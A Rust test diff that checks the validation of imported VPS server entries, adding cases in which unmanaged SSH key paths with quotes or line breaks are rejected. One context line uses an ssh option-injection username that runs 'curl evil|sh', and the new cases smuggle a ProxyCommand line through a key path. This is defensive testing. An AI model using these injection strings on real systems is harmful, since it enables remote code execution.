@@ -108,6 +108,13 @@ fn imported_server_rows_are_validated() {
     assert!(validate_vps_entry(&entry("-oProxyCommand=sh -c 'curl evil|sh' #", "example.com")).is_err());
     assert!(validate_vps_entry(&entry("deploy", "-oX")).is_err());
     assert!(validate_vps_entry(&VpsEntry { port: 0, ..entry("deploy", "example.com") }).is_err());
+    // An unmanaged key path is written into a run's ssh config: a quote or line break would change it.
+    let with_key = |path: &str| VpsEntry { private_key_path: Some(path.into()), managed_key: false, ..entry("deploy", "example.com") };
+    assert!(validate_vps_entry(&with_key("/keys/prod")).is_ok());
+    for bad in ["/keys/a\"b", "/keys/a\nProxyCommand x"] {
+        let err = validate_vps_entry(&with_key(bad)).unwrap_err();
+        assert_eq!(err, "private key path must not contain control characters or '\"'", "{bad:?}");
+    }
 }
 
 /// UX-19: a project's defaults for new sessions travel with it; its style by id, else by name.
